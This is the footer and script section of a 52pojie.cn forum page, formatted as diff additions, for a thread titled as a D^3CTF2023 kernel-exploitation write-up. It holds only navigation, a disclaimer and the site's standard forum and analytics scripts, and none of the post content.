+<td id="v_forums">
+<h3 class="mbn pbn bbda xg1">浏览过的版块</h3>
+<ul class="xl xl1">
+<li><a href="forum-32-1.html">『病毒分析区』</a></li><li><a href="forum-41-1.html">『安全工具区』</a></li><li><a href="forum-22-1.html">『UnPackMe◇CrackMe◇KeyGenMe◇ReverseMe』</a></li><li><a href="forum-5-1.html">『脱壳破解区』</a></li></ul>
+</td>
+</tr>
+</table>
+</div>
+<div id="md_51_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>五年荣誉奖章</h4>
+<p>授予注册吾爱破解论坛五年老会员。</p>
+</div>
+</div>
+
+
+</div>
+
+<div class="wp mtn">
+<div id="diy3" class="area"></div>
+</div>
+
+	</div>
+<div class="wp vw50_kfc_f"><div class="res-footer-note"><P align=left><BR><FONT color=#ff0000>免责声明：<BR>吾爱破解所发布的一切破解补丁、注册机和注册信息及软件的解密分析文章仅限用于学习和研究目的；不得将上述内容用于商业或者非法用途，否则，一切后果请用户自负。本站信息来自网络，版权争议与本站无关。您必须在下载后的24个小时之内，从您的电脑中彻底删除上述内容。如果您喜欢该程序，请支持正版软件，购买注册，得到更好的正版服务。如有侵权请邮件与我们联系处理。</FONT></P>
+<P align=right><FONT color=#ff0000 face="Comic Sans MS">Mail To:Service@52pojie.cn</FONT></P></div></div><div id="pjf" hidden class="pjf-b pjf-44 pjf-mh" style="bottom:70px;right:5px;z-index:99" data-css="source/plugin/pojie52_float/static/float.css?v=1.2.2" data-mw="740"><div><a href="forum.php?mod=post&amp;action=reply&amp;fid=59&amp;tid=1784403&amp;extra=page%253D1%2526filter%253Ddigest%2526digest%253D1&amp;page=1" onclick="showWindow('reply',this.href);return false" title="快速回复"><em class="pjf-i pjf-i-reply"></em><b>快速<br>回复</b></a></div><div><a id="pjf_f" href="home.php?mod=spacecp&amp;ac=favorite&amp;type=thread&amp;id=1784403&amp;formhash=016523f8" onclick="showWindow('k_favorite',this.href,'get',0);return false" title="收藏帖子" data-s="人已收藏"><em class="pjf-i pjf-i-fav"></em><b>收藏<br>帖子</b></a></div><div><a id="pjf_c" href="https://www.52pojie.cn/thread-1784403-1-1.html" title="复制链接" data-t="[D^3CTF2023]d3kcache: 从 null-byte cross-cache overflow 到任意物理内存读写" data-s="(出处: 吾爱破解 - 52pojie.cn)" data-ok="链接已复制" data-no="复制失败，请手动复制"><em class="pjf-i pjf-i-copy"></em><b>复制<br>链接</b></a><i id="pjf_m"></i></div><div><a href="forum-59-1.html" title="返回列表"><em class="pjf-i pjf-i-list"></em><b>返回<br>列表</b></a></div><div id="pjf_w"><a id="pjf_wb" href="javascript:;" title="关注微信"><em class="pjf-i pjf-i-wx"></em><b>关注<br>微信</b></a><div class="p"><img data-src="https://attach.52pojie.cn/weixin.jpg" width="180" height="180" alt="关注微信"></div></div><div id="pjf_t" class="h"><a id="pjf_tb" href="javascript:;" title="返回顶部"><em class="pjf-i pjf-i-top"></em><b>返回<br>顶部</b></a></div></div>
+
+
+
+
+
+
+<div id="ft" class="wp cl">
+<div id="flk" class="y">
+<p>
+<a href="forum.php?mod=rss" target="_blank" >RSS订阅</a><span class="pipe">|</span><a href="forum.php?mod=misc&action=showdarkroom" >小黑屋</a><span class="pipe">|</span><a href="thread-2084166-1-1.html" target="_blank" >处罚记录</a><span class="pipe">|</span><a href="mailto:Service@52pojie.cn" target="_blank" >联系我们</a><span class="pipe">|</span><strong><a href="https://www.52pojie.cn" target="_blank">吾爱破解 - 52pojie.cn</a></strong>
+( <a href="https://beian.miit.gov.cn/" rel="nofollow" target="_blank">京ICP备16042023号 | 京公网安备 11010502030087号</a> )</p>
+<p class="xs0">
+GMT+8, 2026-12-21 02:48<span id="debuginfo">
+</span>
+</p>
+</div>
+<div id="frt">
+<p>Powered by <strong>Discuz!</strong></p>
+<p class="xs0">Copyright &copy; 2001-2020, Tencent Cloud.</p>
+</div></div>
+
+
+
+<div id="scrolltop">
+<span><a href="forum.php?mod=post&amp;action=reply&amp;fid=59&amp;tid=1784403&amp;extra=page%3D1%26filter%3Ddigest%26digest%3D1&amp;page=1" onclick="showWindow('reply', this.href)" class="replyfast" title="快速回复"><b>快速回复</b></a></span>
+<span hidefocus="true"><a title="返回顶部" onclick="window.scrollTo('0','0')" class="scrolltopa" ><b>返回顶部</b></a></span>
+<span>
+<a href="forum-59-1.html" hidefocus="true" class="returnlist" title="返回列表"><b>返回列表</b></a>
+</span>
+</div>
+
+<script>var STYLEID = '1', STATICURL = 'https://static.52pojie.cn/static/', IMGDIR = 'https://static.52pojie.cn/static/image/common', VERHASH = 'ynO', charset = 'gbk', discuz_uid = '2100046', cookiepre = 'htVC_2132_', cookiedomain = '', cookiepath = '/', showusercard = '0', attackevasive = '0', disallowfloat = 'login|newthread', creditnotice = '1|威望|点,2|吾爱币|CB,3|贡献值|点,4|悬赏值|点,5|采纳率|%,6|热心值|点,8|违规|次', defaultstyle = './template/default/style/t5', REPORTURL = 'aHR0cHM6Ly93d3cuNTJwb2ppZS5jbi9mb3J1bS5waHA/bW9kPXZpZXd0aHJlYWQmdGlkPTE3ODQ0MDMmZXh0cmE9cGFnZSUzRDElMjZmaWx0ZXIlM0RkaWdlc3QlMjZkaWdlc3QlM0Qx', SITEURL = 'https://www.52pojie.cn/', JSPATH = 'https://static.52pojie.cn/cache/', CSSPATH = 'https://static.52pojie.cn/cache/style_', DYNAMICURL = '';</script><script src="https://static.52pojie.cn/cache/common.js?ynO"></script><script>HTMLNODE.className += ' widthauto'</script><script src="https://static.52pojie.cn/cache/forum.js?ynO"></script><script>
+initSearchmenu('scbar', '');
+</script><script src="https://static.52pojie.cn/highlight/highlight.min.js" charset="utf-8"></script><script>hljs.initHighlightingOnLoad();</script><script src="https://lib.baomitu.com/tocbot/4.18.0/tocbot.min.js"></script><script>var fid = parseInt('59'), tid = parseInt('1784403');</script><script src="https://static.52pojie.cn/cache/forum_viewthread.js?ynO"></script><script>zoomstatus = parseInt(1);var imagemaxwidth = '1080';var aimgcount = new Array();</script><script>(function(){var basePath = window.location.href.split('#')[0].split('/').pop();tocbot.init({tocSelector: '#markdown_toc_46678094',contentSelector: '#postmessage_46678094',headingSelector: 'h1, h2, h3',collapseDepth: 0,ignoreSelector: '.attach_nopermission h3',basePath: basePath});})();</script><script>
+var postminchars = parseInt('8');
+var postmaxchars = parseInt('0');
+var disablepostctrl = parseInt('0');
+</script><script src="https://static.52pojie.cn/cache/seditor.js?ynO"></script><script src="https://static.52pojie.cn/cache/at.js?ynO"></script><script>(function(w,d){if(w.__pjeRrInit)return;w.__pjeRrInit=1;var el=d.getElementById("pje_rr");if(!el)return;var uid=el.getAttribute("data-u")||(w.discuz_uid?String(w.discuz_uid):"");var msg=el.getAttribute("data-m")||"";if(!uid||!msg)return;var key="pje_rr_"+uid,TTL=(parseInt(el.getAttribute("data-d"),10)||7)*86400000,MAX=parseInt(el.getAttribute("data-n"),10)||10,pending="";var reM=null,reSm=null,reBb=null,reWs=null,reP=null;function esc(s){return String(s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;").replace(/\r?\n/g,"<br>");}function initRe(){if(reM)return;reM=new RegExp("\\[(img|media|audio|flash|attach|attachimg)\\b[^\\]]*\\][\\s\\S]*?\\[/\\1\\]","gi");reSm=new RegExp("\\{:(?:soso_[a-z0-9_]+|\\d+_\\d+):\\}","gi");reBb=new RegExp("\\[/?(?:b|i|u|s|color|size|font|align|url|email|indent|float|list|\\*|p|backcolor|free|hide|postbg|qq|img|attach|attachimg|code|media|audio|flash|table|tr|td|hr|fly|sup|sub|quote)(?:=[^\\]]*)?\\]","gi");reWs=new RegExp("[\\s\\u00A0\\u3000\\u200B-\\u200F\\u20E3\\uFE00-\\uFE0F\\uFEFF]+","g");try{reP=new RegExp("[\\p{P}\\p{S}\\p{C}]+","gu");}catch(e){reP=new RegExp("[!\"#$%&'()*+,\\-./:;<=>?@\\[\\\\\\]^_`{|}~\\u3001-\\u303F\\uFF00-\\uFFEF\\u2010-\\u2027]+","g");}}function fp(raw){if(!raw)return "";initRe();var s=String(raw),i;s=s.replace(reM,"").replace(reSm,"").replace(reBb,"").replace(reWs,"").replace(reP,"").toLowerCase();var len=w.Array&&Array.from?Array.from(s).length:s.length;if(len<4)return "";var h=2166136261;for(i=0;i<s.length;i++){h^=s.charCodeAt(i);h=(h+(h<<1)+(h<<4)+(h<<7)+(h<<8)+(h<<24))>>>0;}return h.toString(36);}function loadList(){var now=+new Date(),raw=w.localStorage.getItem(key),arr=[],out=[],i;if(raw){arr=JSON.parse(raw);if(Object.prototype.toString.call(arr)!=="[object Array]")arr=[];}for(i=0;i<arr.length;i++){if(arr[i]&&arr[i].length>=2&&typeof arr[i][0]==="string"&&(now-Number(arr[i][1]))<TTL)out.push([arr[i][0],Number(arr[i][1])]);}if(out.length>MAX)out=out.slice(out.length-MAX);return out;}function hasHash(h){var list=loadList(),i;for(i=0;i<list.length;i++){if(list[i][0]===h)return true;}return false;}function saveHash(h){if(!h)return;var now=+new Date(),list=loadList(),out=[],i;for(i=0;i<list.length;i++){if(list[i][0]!==h)out.push(list[i]);}out.push([h,now]);if(out.length>MAX)out=out.slice(out.length-MAX);w.localStorage.setItem(key,JSON.stringify(out));}function hookSucceed(){var orig=w.succeedhandle_fastpost;if(typeof orig==="function"&&!orig.__pjeW){var wr=function(){try{if(pending){saveHash(pending);pending="";}}catch(x){pending="";}return orig.apply(this,arguments);};wr.__pjeW=1;w.succeedhandle_fastpost=wr;}}function wrapPc(){var orig=w.fastpostvalidate;if(typeof orig==="function"&&!orig.__pjeW){var wr=function(theform,noajaxpost){try{var m=theform&&theform.message?theform.message.value:"";var h=fp(m);if(h){if(hasHash(h)){if(typeof w.showError==="function"){w.showError(esc(msg));}else{w.alert(msg);}return false;}pending=h;hookSucceed();}else{pending="";}}catch(x){pending="";}return orig.apply(this,arguments);};wr.__pjeW=1;w.fastpostvalidate=wr;}}wrapPc();if(!w.fastpostvalidate||!w.fastpostvalidate.__pjeW){if(d.readyState==="loading")d.addEventListener("DOMContentLoaded",wrapPc);w.addEventListener("load",wrapPc);}})(window,document);</script><script>if(getcookie('fastpostrefresh') == 1) {$('fastpostrefresh').checked=true;}</script><script>
+$("fastpostmessage").style.background = 'url(https://static.52pojie.cn/static/image/common/bj.gif) no-repeat left top';
+
+$("fastpostmessage").onfocus = function (){
+$("fastpostmessage").style = '';
+}
+$("fastpostmessage").onblur = function (){
+if($("fastpostmessage").value == ''){
+$("fastpostmessage").style.background = 'url(https://static.52pojie.cn/static/image/common/bj.gif) no-repeat left top';
+}
+}
+
+ </script><script>
+new lazyload();
+</script><script>document.onkeyup = function(e){keyPageScroll(e, 0, 1, 'forum.php?mod=viewthread&tid=1784403&extra=page%3D1%26filter%3Ddigest%26digest%3D1', 1);}</script><script>
+function succeedhandle_followmod(url, msg, values) {
+var fObj = $('followmod_'+values['fuid']);
+if(values['type'] == 'add') {
+fObj.innerHTML = '不收听';
+fObj.href = 'home.php?mod=spacecp&ac=follow&op=del&fuid='+values['fuid'];
+} else if(values['type'] == 'del') {
+fObj.innerHTML = '收听TA';
+fObj.href = 'home.php?mod=spacecp&ac=follow&op=add&hash=016523f8&fuid='+values['fuid'];
+}
+}
+fixed_avatar([46678094,46685314,46685722,46689225,46693235,46698352,46698478,46717985,46723082,46723777], 1);
+</script><script src="source/plugin/pojie52_float/static/float.js?v=1.2.2" defer></script><script src="source/plugin/zxsq_markdown/js/code-tools.js?ver=2.8.6"></script><script src="source/plugin/zxsq_markdown/js/zoom.js?ver=2.8.6"></script><script type="text/x-mathjax-config">
+	MathJax.Hub.Config({ 
+		tex2jax: {
+			inlineMath: [["$","$"], ['\\(','\\)']],
+			processClass: "math-render",
+			ignoreClass: "pct",
+		},
+		skipTags: ['script', 'noscript', 'style', 'textarea', 'pre','code','a'],
+		showProcessingMessages: false,
+		messageStyle: "none",
+		TeX: { equationNumbers: {autoNumber: "AMS"} },
+	});
+</script><script src="https://lib.baomitu.com/mathjax/latest/MathJax.js?config=TeX-AMS-MML_HTMLorMML&noContrib"></script><script>
+var mw_brush = eval({"asm":["Asm","true"],"c":["C","true"],"cpp":["C++","true"],"csharp":["C#","true"],"java":["Java","true"],"python":["Python","true"],"lua":["Lua","true"],"html":["HTML","true"],"php":["PHP","true"],"javascript":["JavaScript","true"],"css":["CSS","true"],"golang":["Golang","true"],"objc":["Objective-C","true"],"applescript":["AppleScript","true"],"actionscript3":["Actionscript3","true"],"bash":["Bash shell","true"],"coldfusion":["ColdFusion","true"],"delphi":["Delphi","true"],"diff":["Diff","true"],"erlang":["Erlang","true"],"groovy":["Groovy","true"],"javafx":["JavaFX","true"],"pascal":["Pascal","true"],"patch":["Patch","true"],"perl":["Perl","true"],"text":["Plain Text","true"],"powershell":["PowerShell","true"],"ruby":["Ruby","true"],"rails":["Ruby on Rails","true"],"sass":["Sass","true"],"scala":["Scala","true"],"scss":["Scss","true"],"shell":["Shell","true"],"sql":["SQL","true"],"vb":["Visual Basic","true"],"vbnet":["Visual Basic .NET","true"],"xhtml":["XHTML","true"],"xml":["XML","true"],"xslt":["XSLT","true"],"aauto":["AAuto","true"],"il":["IL","true"]});
+var mw_gutter = 1;
+var mw_lang_codebox = { 'select_lang': '请输入要插入的代码<br>选择语言：', 'show_gutter': '显示行号：', 'your_code': '你的代码：', 'close': '关闭', 'submit': '提交', 'cancle': '取消' };
+</script><script src="https://static.52pojie.cn/mw_syntaxhighlighter/static/js/mw_syntaxhighlighter.js?ynO"></script><script reload="1">mw_syntaxhighlighter("fastpost");</script><script src="/static/js/index.min.js" async defer></script><script src="https://static.52pojie.cn/noti/noti.js?ynO"></script><script>
+time=1797792519;
+activemode = true;
+hookCredit();
+if(activemode)ifvisible.now();
+setTimeout(function () { noti_run('&type=3_3_1&h=016523f8', 10000, 180000);}, 90000);
+</script><script>
+var _hmt = _hmt || [];
+(function() {
+ var hm = document.createElement("script");
+ hm.src = "https://hm.baidu.com/hm.js?46d556462595ed05e05f009cdafff31a";
+ var s = document.getElementsByTagName("script")[0]; 
+ s.parentNode.insertBefore(hm, s);
+})();
+</script><script src="home.php?mod=spacecp&ac=pm&op=checknewpm&rand=1797792519"></script><script src="home.php?mod=spacecp&ac=follow&op=checkfeed&rand=1797792519"></script><script>_attachEvent(window, 'scroll', function () { showTopLink(); });checkBlind();</script></body>
+</html>
